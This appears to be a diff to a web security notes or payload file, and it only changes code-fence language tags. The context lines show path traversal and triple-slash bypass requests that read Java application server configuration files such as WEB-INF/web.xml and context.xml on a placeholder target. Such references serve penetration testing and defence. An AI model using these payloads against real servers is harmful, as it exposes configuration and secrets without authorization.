@@ -69,7 +69,7 @@ echo -e "GET ../app/WEB-INF/web.xml HTTP/1.1\r\nHost: target.example.com\r\n\r\n
 
 **Targets:**
 
-```
+```http
 GET ../app/WEB-INF/web.xml HTTP/1.1
 GET ../app/META-INF/context.xml HTTP/1.1
 GET ../app/WEB-INF/classes/... HTTP/1.1
@@ -78,7 +78,7 @@ GET ../app/WEB-INF/weblogic.xml HTTP/1.1
 
 URL-encoded variant (proxies requiring leading slash):
 
-```
+```http
 GET /../app/WEB-INF/web.xml HTTP/1.1
 ```
 
@@ -101,7 +101,7 @@ Java app servers (Tomcat, JBoss, GlassFish) may expose `WEB-INF/` when URL
 routing encounters triple slashes + non-standard path prefix. Container
 normalizes path differently from access control → restriction skipped.
 
-```
+```text
 https://target.example.com/en-US///WEB-INF/web.xml
 https://target.example.com/en-US///WEB-INF/web.xml.xhtml
 ```
